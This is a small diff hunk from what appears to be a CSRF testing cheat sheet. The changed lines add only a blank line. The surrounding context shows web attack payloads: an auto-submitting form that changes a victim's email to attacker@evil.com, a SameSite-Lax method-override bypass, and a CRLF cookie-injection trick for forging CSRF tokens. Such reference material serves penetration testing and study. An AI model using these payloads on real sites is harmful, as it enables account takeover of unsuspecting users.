@@ -61,6 +61,7 @@ Methodology: enumerate state-changing endpoints → test token modes (omit/swap/
   <input type=hidden name=email value=attacker@evil.com>
 </form><script>document.forms[0].submit()</script>
 ```
+
 **SameSite-Lax method-override bypass**: `<script>location='https://target/change-email?email=pwn@evil.com&_method=POST'</script>`
 **Cookie-injection bypass**: trigger CRLF via `?search=test%0d%0aSet-Cookie:%20csrf=fake` then submit form with matching token.
 
